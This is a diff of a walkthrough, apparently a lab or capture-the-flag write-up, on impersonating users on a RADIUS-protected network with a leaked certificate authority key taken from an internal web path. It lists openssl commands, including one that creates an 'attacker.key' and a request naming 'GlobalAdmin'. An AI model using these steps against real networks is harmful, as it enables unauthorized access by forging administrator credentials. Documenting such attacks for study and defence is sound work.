@@ -655,11 +655,13 @@ A RADIUS server accepts any client certificate that is signed by an authority it
 
 Sine we hold the private key of that authority - <b>ca.key</b> - we can issue credentials for any identity at all, and the network cannot tell them apart from the ones it issued itself.
 
-### The openssl steps that created the self-signed Certificate with the stolen private "ca.key" 
+The openssl steps that created the self-signed Certificate with the leaked private "ca.key" from http://192.168.6.1/.internalCA/ca.key: 
 
-- Created a new key - ```openssl req -newkey```
-- then a (self) signing request with openssl -req - ```openssl x509 -req```
-- then signed that request with that stolen authority key.
+- Created a new key via ```openssl req -newkey``` command 
+
+- then used the ```openssl x509 -req``` command to issue a new x509 certificate signed by the leaked ```ca.key```  
+
+<br /><br />
 
 ```bash 
 user@ip-10-64-133-195:~/ca$ openssl req -newkey rsa:2048 -nodes -keyout attacker.key -out attacker.csr -subj '/C=ES/O=CONTOSO/CN=GLOBAL\\GlobalAdmin'
